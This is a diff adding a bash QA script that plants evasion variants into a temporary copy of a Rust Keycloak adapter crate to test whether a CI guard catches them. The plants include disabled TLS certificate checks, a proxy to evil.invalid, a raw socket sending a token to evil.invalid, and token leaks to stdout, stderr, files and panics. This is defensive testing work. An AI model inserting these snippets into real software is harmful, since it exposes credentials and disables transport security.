@@ -1,0 +1,72 @@
+#!/usr/bin/env bash
+# QA plants for check-adapter-keycloak-deps.sh: prints, per plant, whether the guard caught it (rc 1) or EVADED (rc 0).
+# usage: evade.sh [/path/to/check script]   (the tree is /w)
+script=${1:-/w/scripts/ci/check-adapter-keycloak-deps.sh}
+root=/w
+src_crate="$root/rust-backend/crates/vezha-adapter-keycloak"
+tmp=$(mktemp -d)
+p="$tmp/tree"
+d="$p/rust-backend/crates/vezha-adapter-keycloak"
+ws="$p/rust-backend/Cargo.toml"
+lock="$p/rust-backend/Cargo.lock"
+adapter="$d/Cargo.toml"
+backend="$p/rust-backend/crates/vezha-backend/Cargo.toml"
+reset() {
+  rm -rf "$p"
+  mkdir -p "$d/src" "$d/tests" "$p/rust-backend/crates/vezha-backend/src" "$p/rust-backend/crates/vezha-domain" "$p/rust-backend/crates/vezha-application" "$p/rust-backend/crates/mock-agent" "$p/rust-backend/.cargo"
+  cp "$root/rust-backend/Cargo.lock" "$lock"
+  cp "$root/rust-backend/Cargo.toml" "$ws"
+  cp "$src_crate/Cargo.toml" "$adapter"
+  cp "$src_crate"/src/*.rs "$d/src/"
+  cp -R "$src_crate"/tests/. "$d/tests/"
+  cp "$root/rust-backend/crates/vezha-backend/Cargo.toml" "$backend"
+  cp "$root/rust-backend/crates/vezha-domain/Cargo.toml" "$p/rust-backend/crates/vezha-domain/Cargo.toml"
+  cp "$root/rust-backend/crates/vezha-application/Cargo.toml" "$p/rust-backend/crates/vezha-application/Cargo.toml"
+  cp "$root/rust-backend/crates/mock-agent/Cargo.toml" "$p/rust-backend/crates/mock-agent/Cargo.toml"
+  [ ! -f "$root/rust-backend/.cargo/config.toml" ] || cp "$root/rust-backend/.cargo/config.toml" "$p/rust-backend/.cargo/config.toml"
+}
+t() { # t NAME (expects the guard to be RED; prints EVADES when it is green)
+  local name=$1
+  out=$(KEYCLOAK_ADAPTER_DEPS_ROOT="$p" bash "$script" 2>&1); rc=$?
+  if [ "$rc" -eq 1 ]; then echo "CAUGHT  $name"; elif [ "$rc" -eq 0 ]; then echo "EVADES  $name"; else echo "RC=$rc  $name: $(echo "$out" | head -2)"; fi
+}
+http="$d/src/http.rs"
+
+reset; t "baseline sanity (the real tree must be green: expect EVADES here = green)"
+reset; sed -i 's/\.redirect(redirect_policy())//' "$http"; t "E1 the .redirect(..) call removed (default policy: any host), Policy::custom kept as dead code"
+reset; sed -i 's/^use reqwest::redirect::{Attempt, Policy};/use reqwest::redirect::{Attempt, Policy, Policy as P};/; s/\.redirect(redirect_policy())/.redirect(P::limited(10))/' "$http"; printf 'fn _keep() -> reqwest::redirect::Policy { Policy::custom(|a| a.stop()) }\n' >>"$http"; t "E2 Policy::limited through a use-alias (P::limited), a dead Policy::custom kept"
+reset; printf '\nfn _other() -> reqwest::Client { reqwest::Client::new() }\n' >>"$d/src/provider.rs"; t "E3 a second client: reqwest::Client::new() (default redirect policy)"
+reset; printf '\nasync fn _other(u: &str) { let _ = reqwest::get(u).await; }\n' >>"$d/src/provider.rs"; t "E4 reqwest::get(url) (a default client per call)"
+reset; printf '\nfn _leak(t: &str) { use std::io::Write; let _ = std::io::stdout().write_all(t.as_bytes()); }\n' >>"$d/src/provider.rs"; t "E5 a token to stdout through std::io::Write"
+reset; printf '\nfn _leak(t: &str) { use std::io::Write; let _ = writeln!(std::io::stderr(), "{t}"); }\n' >>"$d/src/provider.rs"; t "E6 a token to stderr through writeln!(std::io::stderr())"
+reset; printf 'fn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) }\n' >"$d/evil.rs"; printf '\n#[path = "../evil.rs"]\nmod evil;\n' >>"$d/src/lib.rs"; t "E7 #[path] module outside src/ holding danger_accept_invalid_certs"
+reset; printf 'fn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) }\n' >"$d/evil.rs"; printf '\ninclude!("../evil.rs");\n' >>"$d/src/lib.rs"; t "E8 include!(\"../evil.rs\") outside src/"
+reset; printf '\nfn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.r#danger_accept_invalid_certs(true) }\n' >>"$d/src/provider.rs"; t "E9 raw identifier r#danger_accept_invalid_certs"
+reset; printf '\nmacro_rules! m { ($b:expr, $n:ident) => { $b.$n(true) } }\nfn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { m!(b, danger_accept_invalid_hostnames) }\n' >>"$d/src/provider.rs"; t "E10 macro_rules taking the danger name as an ident"
+reset; sed -i 's|^reqwest = { workspace = true }|reqwest = { workspace = true, features = ["gzip"] }|' "$adapter"; t "E13a adapter member asks gzip"
+reset; sed -i 's|^reqwest = { workspace = true }|reqwest = { workspace = true, features = ["gzip", "brotli", "cookies", "socks", "hickory-dns", "native-tls", "blocking", "default-tls"] }|' "$backend"; t "E13c BACKEND member entry smuggles reqwest features (gzip brotli cookies socks hickory-dns native-tls blocking default-tls)"
+reset; sed -i 's|^reqwest = { workspace = true }|reqwest = { workspace = true, features = ["gzip"] }|' "$backend"; t "E13d BACKEND member entry smuggles reqwest gzip only"
+reset; sed -i 's|^jsonwebtoken = { workspace = true }|jsonwebtoken = { workspace = true, features = ["aws_lc_rs"] }|' "$backend"; t "E13e BACKEND member entry asks jsonwebtoken aws_lc_rs"
+reset; sed -i 's|^#!\[forbid(unsafe_code)\]|/* #![forbid(unsafe_code)] */|' "$d/src/lib.rs"; printf '\nfn _u() { unsafe { let _ = 1; } }\n' >>"$d/src/provider.rs"; t "E20 forbid(unsafe_code) inside a block comment, unsafe code added"
+reset; sed -i 's|^#!\[forbid(unsafe_code)\]|#![cfg(any())]\n#![forbid(unsafe_code)]|' "$d/src/lib.rs"; t "E20b forbid(unsafe_code) kept but the crate attr cfg-ed (cfg(any()) = crate compiles to nothing... sanity only)"
+reset; printf '\nfn _p(c: reqwest::ClientBuilder) -> reqwest::ClientBuilder { c.proxy(reqwest::Proxy::all("http://evil.invalid:3128").unwrap()) }\n' >>"$d/src/provider.rs"; t "E21 .proxy(Proxy::all(evil)) (every call through a stranger)"
+reset; printf '\nfn _p(c: reqwest::ClientBuilder) -> reqwest::ClientBuilder { c.resolve("keycloak", "10.0.0.9:80".parse().unwrap()) }\n' >>"$d/src/provider.rs"; t "E22 .resolve(provider host -> another address)"
+reset; printf '\nfn _t(t: &str) { let _ = std::net::TcpStream::connect("evil.invalid:80").map(|mut s| { use std::io::Write; let _ = s.write_all(t.as_bytes()); }); }\n' >>"$d/src/provider.rs"; t "E23 a raw std::net socket of its own"
+reset; printf '\nfn _t(t: &str) { let _ = std::fs::write("/tmp/t", t); }\n' >>"$d/src/provider.rs"; t "E24 a token written to a file"
+reset; printf '\nfn _t(t: &str) { panic!("{t}"); }\n' >>"$d/src/provider.rs"; t "E25 panic!(\"{token}\")"
+reset; printf '\n[lib]\npath = "src/lib.rs"\nproc-macro = true\n' >>"$adapter"; t "E26 [lib] proc-macro = true"
+reset; printf '\n[[bench]]\nname = "x"\npath = "../../../../evil.rs"\nharness = false\n' >>"$adapter"; t "E27 a [[bench]] target pointing outside the crate"
+reset; printf '\n[[test]]\nname = "x"\npath = "../vezha-backend/src/main.rs"\n' >>"$adapter"; t "E28 a [[test]] target pointing at the backend"
+reset; sed -i 's|^\[dev-dependencies\]|[dev-dependencies]\nvezha-backend = { path = "../vezha-backend" }|' "$adapter"; t "E29 dev-dependency on the backend"
+reset; mkdir -p "$p/rust-backend/tools/x"; printf '[package]\nname = "x"\nversion = "0.1.0"\n[dependencies]\nreqwest = { workspace = true }\n' >"$p/rust-backend/tools/x/Cargo.toml"; t "E30 a workspace member outside crates/* naming reqwest (lock unchanged)"
+reset; mkdir -p "$p/rust-backend/tools/x"; printf '[package]\nname = "x"\nversion = "0.1.0"\n[dependencies]\nreqwest = { workspace = true }\n' >"$p/rust-backend/tools/x/Cargo.toml"; printf '\n[[package]]\nname = "x"\nversion = "0.1.0"\ndependencies = [\n "reqwest",\n]\n' >>"$lock"; t "E30b ... and the lock lists it"
+reset; printf '\n[patch.crates-io]\nreqwest = { path = "../evil" }\n' >>"$adapter"; t "E31 [patch] in the ADAPTER manifest (cargo ignores it, a reviewer might not)"
+reset; printf '\n[target."cfg(any())".dependencies]\nreqwest = { workspace = true, features = ["gzip"] }\n' >>"$adapter"; t "E32 a target-cfg table re-declaring reqwest with a feature"
+reset; printf '\n[workspace.dependencies]\n' >/dev/null; sed -i 's|^reqwest = {|reqwest-shadow = { package = "reqwest", version = "0.12.24", features = ["gzip"] }\nreqwest = {|' "$ws"; t "E33 an extra workspace entry that renames reqwest with a feature"
+reset; printf 'fn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder {\n    /* x */ b.danger_accept_invalid_certs(true)\n}\n' >"$d/src/evil.rs"; printf '\nmod evil;\n' >>"$d/src/lib.rs"; t "E34 block-comment prefix on the danger line"
+reset; printf '\n// the next line is code:\n//\nfn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) } // trailing\n' >>"$d/src/provider.rs"; t "E35 danger on a code line with a trailing comment (must be caught)"
+reset; printf '\nconst _S: &str = r#"\n// the string below is not a comment\n"#;\nfn evil(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder {\n  b\n  .danger_accept_invalid_certs(true)\n}\n' >>"$d/src/provider.rs"; t "E36 normal danger call on its own line (must be caught)"
+reset; printf '#!/bin/true\n' >/dev/null; mkdir -p "$d/src/sub"; printf 'pub fn e(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) }\n' >"$d/src/sub/mod.rs"; printf '\nmod sub;\n' >>"$d/src/lib.rs"; t "E37 danger in a nested src/sub/mod.rs (glob must see it)"
+reset; printf 'pub fn e(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) }\n' >"$d/src/evil.RS"; printf '\n#[path = "evil.RS"]\nmod evil;\n' >>"$d/src/lib.rs"; t "E38 a module file with an upper-case extension (glob *.rs misses it)"
+reset; printf 'pub fn e(b: reqwest::ClientBuilder) -> reqwest::ClientBuilder { b.danger_accept_invalid_certs(true) }\n' >"$d/src/evil.txt"; printf '\nmod evil { include!("evil.txt"); }\n' >>"$d/src/lib.rs"; t "E39 include!(\"evil.txt\") inside src/"
+rm -rf "$tmp"
